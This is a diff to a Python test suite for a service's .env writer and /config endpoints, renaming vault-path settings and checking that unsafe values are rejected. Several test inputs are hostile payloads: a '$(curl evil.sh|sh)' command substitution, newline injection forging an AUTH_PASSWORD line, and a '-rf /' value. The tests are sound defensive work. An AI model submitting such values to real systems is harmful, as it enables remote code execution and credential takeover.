@@ -37,7 +37,7 @@ from services.env_file import read_env, validate_env_value, write_env
 def test_write_env_rejects_dangerous_values(persisted_env, bad_value):
     """Every value write_env() persists must be inert under shell sourcing."""
     with pytest.raises(ValueError):
-        write_env({"OBSIDIAN_VAULT_PATH": bad_value})
+        write_env({"JOIDY_VAULT_PATH": bad_value})
     # Nothing may be written — not even a partial file.
     assert persisted_env.read_text() == ""
 
@@ -53,14 +53,14 @@ def test_write_env_accepts_legit_values(persisted_env):
     """Real-world .env values (spaces, cron fields, bcrypt $) still pass."""
     write_env(
         {
-            "OBSIDIAN_VAULT_PATH": "/home/user/My Vault",
+            "JOIDY_VAULT_PATH": "/home/user/My Vault",
             "AUTH_PASSWORD": "$2b$12$LJ3m4y9Q2mQ0f8XwV1JkOeJ3m4y9Q2mQ0f8XwV1JkOeJ3m4y9Q2mQ0f",
             "BACKUP_SCHEDULE": "0 3 * * *",
             "SECRET_KEY": "",
         }
     )
     env = read_env()
-    assert env["OBSIDIAN_VAULT_PATH"] == "/home/user/My Vault"
+    assert env["JOIDY_VAULT_PATH"] == "/home/user/My Vault"
     assert env["AUTH_PASSWORD"].startswith("$2b$")
     assert env["BACKUP_SCHEDULE"] == "0 3 * * *"
 
@@ -76,21 +76,38 @@ def test_write_env_allows_json_quotes_only_for_whitelisted_keys(persisted_env):
 
 
 def test_validate_env_value_normalizes_paths():
-    assert validate_env_value("OBSIDIAN_VAULT_PATH", "/tmp//vault/") == "/tmp/vault"
-    assert validate_env_value("OBSIDIAN_VAULT_PATH", "~/Documentos/notas") == "~/Documentos/notas"
+    assert validate_env_value("JOIDY_VAULT_PATH", "/tmp//vault/") == "/tmp/vault"
+    assert validate_env_value("JOIDY_VAULT_PATH", "~/Documentos/notas") == "~/Documentos/notas"
+
+
+def test_validate_env_value_preserves_dot_slash_prefix():
+    # "./data/vault" must NOT collapse to "data/vault": in .env that value
+    # feeds docker-compose mounts, where a bare relative path parses as a
+    # named volume — the stripped form broke `compose down` in the #2615 e2e
+    # teardown ("service \"worker\" refers to undefined volume data/vault").
+    assert validate_env_value("JOIDY_VAULT_PATH", "./data/vault") == "./data/vault"
+    assert validate_env_value("JOIDY_VAULT_PATH", "./data//vault/") == "./data/vault"
+    assert validate_env_value("JOIDY_VAULT_PATH", "./../outside") == "../outside"
 
 
 def test_validate_env_value_accepts_spaces_in_paths():
     # Paths legitimately contain spaces — they are a blocklist check, not a
     # charset whitelist (unicode names keep working too).
-    assert validate_env_value("OBSIDIAN_VAULT_PATH", "/home/user/Música Vault").endswith("Vault")
+    assert validate_env_value("JOIDY_VAULT_PATH", "/home/user/Música Vault").endswith("Vault")
+
+
+def test_validate_env_value_legacy_obsidian_names_still_validate():
+    # Deprecated env names keep their validators during the transition
+    # (#2492) — on-disk values and fallback reads must not regress.
+    assert validate_env_value("OBSIDIAN_VAULT_PATH", "~/Documentos/notas") == "~/Documentos/notas"
+    assert validate_env_value("OBSIDIAN_WEBHOOK_SECRET", "tok-abc_123") == "tok-abc_123"
 
 
 @pytest.mark.parametrize(
     "key,value",
     [
-        ("OBSIDIAN_VAULT_PATH", "-rf /"),  # leading dash is not a path
-        ("OBSIDIAN_VAULT_PATH", "C:\\vault"),
+        ("JOIDY_VAULT_PATH", "-rf /"),  # leading dash is not a path
+        ("JOIDY_VAULT_PATH", "C:\\vault"),
         ("DAILY_NOTES_FOLDER", "/etc"),  # must stay relative
         ("DAILY_NOTES_FOLDER", "../outside"),
         ("TELEGRAM_ALLOWED_USER_ID", "123abc"),
@@ -130,8 +147,8 @@ def test_validate_env_value_accepts_valid(key, value):
 
 
 def test_post_config_rejects_newline_injection(client: TestClient, persisted_env):
-    """Issue verification: POST /config {"obsidian_vault_path":"x\\nAUTH_PASSWORD=y"} → 400."""
-    resp = client.post("/config", json={"obsidian_vault_path": "x\nAUTH_PASSWORD=y"})
+    """Issue verification: POST /config {"vault_path":"x\\nAUTH_PASSWORD=y"} → 400."""
+    resp = client.post("/config", json={"vault_path": "x\nAUTH_PASSWORD=y"})
     assert resp.status_code == 400
     # .env must be untouched — the forged AUTH_PASSWORD line never landed.
     assert persisted_env.read_text() == ""
@@ -139,7 +156,7 @@ def test_post_config_rejects_newline_injection(client: TestClient, persisted_env
 
 
 def test_post_config_rejects_command_substitution(client: TestClient, persisted_env):
-    resp = client.post("/config", json={"obsidian_vault_path": "$(curl evil.sh|sh)"})
+    resp = client.post("/config", json={"vault_path": "$(curl evil.sh|sh)"})
     assert resp.status_code == 400
     assert persisted_env.read_text() == ""
 
@@ -152,12 +169,12 @@ def test_post_config_rejects_per_key_violations(client: TestClient, persisted_en
 
 
 def test_post_config_still_accepts_valid_values(client: TestClient, persisted_env, monkeypatch):
-    # The /config handler mutates settings.obsidian_vault_path in place —
+    # The /config handler mutates settings.vault_path in place —
     # restore it so vault confinement keeps the suite root for later tests.
-    monkeypatch.setattr(config_router.settings, "obsidian_vault_path", config_router.settings.obsidian_vault_path)
-    resp = client.post("/config", json={"obsidian_vault_path": "/tmp/new_vault"})
+    monkeypatch.setattr(config_router.settings, "vault_path", config_router.settings.vault_path)
+    resp = client.post("/config", json={"vault_path": "/tmp/new_vault"})
     assert resp.status_code == 200
-    assert read_env()["OBSIDIAN_VAULT_PATH"] == "/tmp/new_vault"
+    assert read_env()["JOIDY_VAULT_PATH"] == "/tmp/new_vault"
 
 
 # ── POST /config/setup (unauthenticated pre-setup) ──────────────────────────
@@ -171,7 +188,7 @@ def test_setup_rejects_malicious_vault_path(client: TestClient, persisted_env, m
     monkeypatch.setattr(config_router.settings, "secret_key", "")
     resp = client.post(
         "/config/setup",
-        json={"auth_password": "pw1234", "obsidian_vault_path": "x\nAUTH_PASSWORD=attacker"},
+        json={"auth_password": "pw1234", "vault_path": "x\nAUTH_PASSWORD=attacker"},
     )
     assert resp.status_code == 400
     # Setup aborted before write_env: no AUTH_PASSWORD/SECRET_KEY persisted.
@@ -184,19 +201,19 @@ def test_setup_happy_path_persists_safe_values(client: TestClient, persisted_env
     # perform_setup mutates process-global settings/os.environ on success —
     # restore them on teardown so the suite's no-auth defaults survive
     # (_effective_auth_password falls back to settings.auth_password).
-    for attr in ("auth_password", "secret_key", "obsidian_vault_path"):
+    for attr in ("auth_password", "secret_key", "vault_path"):
         monkeypatch.setattr(config_router.settings, attr, getattr(config_router.settings, attr))
     monkeypatch.setattr(config_router.settings, "auth_password", "")
     monkeypatch.setattr(config_router.settings, "secret_key", "")
-    monkeypatch.delenv("OBSIDIAN_VAULT_PATH", raising=False)
+    monkeypatch.delenv("JOIDY_VAULT_PATH", raising=False)
 
     resp = client.post(
         "/config/setup",
-        json={"auth_password": "Test-pass-1234", "obsidian_vault_path": "/tmp/vault"},
+        json={"auth_password": "Test-pass-1234", "vault_path": "/tmp/vault"},
     )
     assert resp.status_code == 200
     env = read_env()
     assert env["AUTH_PASSWORD"].startswith("$2")
     assert env["SECRET_KEY"]
-    assert env["OBSIDIAN_VAULT_PATH"] == "/tmp/vault"
-    assert os.environ.get("OBSIDIAN_VAULT_PATH") == "/tmp/vault"
+    assert env["JOIDY_VAULT_PATH"] == "/tmp/vault"
+    assert os.environ.get("JOIDY_VAULT_PATH") == "/tmp/vault"
